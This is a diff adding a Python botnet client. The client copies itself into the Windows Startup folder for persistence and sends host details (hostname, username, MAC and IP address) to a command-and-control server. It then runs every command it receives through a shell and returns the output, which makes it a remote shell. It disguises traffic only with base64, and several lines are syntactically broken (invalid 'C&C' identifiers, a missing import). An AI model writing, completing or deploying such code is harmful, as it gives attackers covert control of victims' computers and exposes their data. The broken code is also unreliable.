@@ -1,0 +1,79 @@
+import socket
+import subprocess
+import os
+import base64
+import time
+import threading
+import json
+import requests
+import hashlib
+import random
+import string
+import platform
+import uuid
+
+
+ENCRYPTION_KEY = b'your_encryption_key_here'
+C&C_SERVER = "c&c_server_ip"
+C&C_PORT = c&c_server_port
+
+def encrypt_data(data):
+    return base64.b64encode(data).decode('utf-8')
+
+def decrypt_data(data):
+    return base64.b64decode(data).decode('utf-8')
+
+def generate_random_string(length):
+    return ''.join(random.choices(string.ascii_letters + string.digits, k=length))
+
+def get_system_info():
+    return {
+        'hostname': socket.gethostname(),
+        'username': os.getenv('USERNAME'),
+        'os': os.name,
+        'architecture': platform.architecture()[0],
+        'python_version': platform.python_version(),
+        'machine': platform.machine(),
+        'processor': platform.processor(),
+        'system': platform.system(),
+        'release': platform.release(),
+        'version': platform.version(),
+        'mac_address': ':'.join(re.findall('..', '%012x' % uuid.getnode())),
+        'ip_address': socket.gethostbyname(socket.gethostname())
+    }
+
+def send_system_info():
+    system_info = get_system_info()
+    encrypted_info = encrypt_data(json.dumps(system_info).encode('utf-8'))
+    requests.post(f'http://{C&C_SERVER}:{C&C_PORT}/register', data={'info': encrypted_info})
+
+def main():
+    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    s.connect((C&C_SERVER, C&C_PORT))
+
+   
+    startup_path = os.path.join(os.getenv('APPDATA'), 'Microsoft', 'Windows', 'Start Menu', 'Programs', 'Startup')
+    if not os.path.exists(startup_path):
+        os.makedirs(startup_path)
+    with open(os.path.join(startup_path, 'botnet.py'), 'w') as f:
+        f.write(open(__file__).read())
+
+    
+    send_system_info()
+
+    while True:
+        data = s.recv(1024)
+        if not data:
+            break
+        decrypted_data = decrypt_data(data)
+        if decrypted_data[:2] == 'cd':
+            os.chdir(decrypted_data[3:])
+        if len(decrypted_data) > 0:
+            cmd = subprocess.Popen(decrypted_data, shell=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE, stdin=subprocess.PIPE)
+            output_bytes = cmd.stdout.read() + cmd.stderr.read()
+            output_str = str(output_bytes, 'utf-8')
+            encrypted_output = encrypt_data(output_str.encode('utf-8'))
+            s.send(encrypted_output.encode('utf-8'))
+
+if __name__ == "__main__":
+    main()
